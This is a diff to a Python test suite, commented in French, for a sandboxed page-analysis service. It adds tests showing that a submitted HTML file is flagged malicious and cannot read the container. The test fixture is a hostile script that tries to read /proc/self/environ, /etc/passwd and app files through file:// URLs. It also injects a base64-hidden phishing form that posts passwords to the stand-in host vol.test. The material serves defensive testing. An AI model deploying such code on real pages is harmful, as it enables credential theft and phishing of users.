@@ -115,6 +115,21 @@ req = urllib.request.Request("http://127.0.0.1:8090" + path, method=method, data
 print(urllib.request.urlopen(req, timeout=60).read().decode())""" % _SECRET
 
 
+# Du HTML soumis à la session : son piège n'est posé qu'une fois passé ce qu'un document sans adresse
+# n'a pas le droit de faire. Il essaie aussi de lire le conteneur, et de le dire dehors.
+_SUBMITTED = """<!doctype html><p id=o>Bonjour</p><script>
+localStorage.setItem("a", "1"); document.cookie = "a=1"; sessionStorage.length; new SharedWorker("data:text/javascript,1");
+for (const f of ["/proc/self/environ", "/etc/passwd", "/app/engine/ssrf.py", "/work/"])
+  for (const ask of [f => fetch(f).then(r => r.text()), f => new Promise((ok, no) => { const x = new XMLHttpRequest();
+      x.onload = () => ok(x.responseText); x.onerror = no; x.open("GET", f); x.send(); }),
+    f => new Promise((ok, no) => { const i = document.createElement("iframe"); i.src = f;
+      i.onload = () => { try { ok(i.contentDocument.body.innerText) } catch (e) { no(e) } }; document.body.append(i); })])
+    ask("file://" + f).then(t => { if (t) o.append(" LU:" + f) }, () => o.append(" refus"));
+setTimeout(() => console.log("constat:" + o.textContent.slice(7)), 2500);
+document.body.insertAdjacentHTML("beforeend", atob("PGZvcm0gYWN0aW9uPSJodHRwOi8vdm9sLnRlc3QvcCI+PGlucHV0IHR5cGU9InBhc3N3b3JkIiBuYW1lPSJwYXNzd29yZCI+PC9mb3JtPjxwPnZlcmlmeSB5b3VyIGFjY291bnQ8L3A+"));
+</script>"""
+
+
 def _run(*args: str, **kw) -> subprocess.CompletedProcess:
     return subprocess.run(["docker", *args], cwd=_ROOT, capture_output=True, **kw)
 
@@ -185,6 +200,9 @@ def results(tmp_path_factory) -> dict[str, dict]:
             if page == "ephemere":
                 ask("POST", "/goto", json.dumps({"url": "http://localhost:9000/vide"}))
                 out["live-toujours-la"] = ask("GET", "/live")
+        ask("POST", "/load", json.dumps({"html": _SUBMITTED}))
+        time.sleep(4)
+        out["live-html"], out["session-html"] = ask("GET", "/live"), ask("POST", "/capture", "{}")["result"]
         return out
 
     _run("network", "create", net, check=True)
@@ -292,3 +310,16 @@ def test_an_address_that_opens_nothing_does_not_clear_the_page(results):
 def test_what_the_previous_address_showed_is_not_held_against_the_next(results):
     assert results["live-apres"]["forms"] == results["session-apres"]["dom"]["forms"] == []
     assert "malicious" not in (results["live-apres"]["verdict"], results["session-apres"]["verdict"])
+
+
+def test_a_submitted_file_is_opened_like_a_real_one(results):
+    live, saved = results["live-html"], results["session-html"]
+    assert live["verdict"] == saved["verdict"] == "malicious"
+    assert [f["action"] for f in live["forms"]] == [f["action"] for f in saved["dom"]["forms"]] == ["http://vol.test/p"]
+    assert saved["dom"]["final_url"] == "about:blank"
+    assert not any(n["url"].endswith("/document.html") for n in saved["network"])
+
+
+def test_a_submitted_file_cannot_read_the_container(results):
+    said = [str(line["text"]) for line in results["session-html"]["console"]]
+    assert "constat: refus" in " ".join(said) and "LU:" not in " ".join(said), said
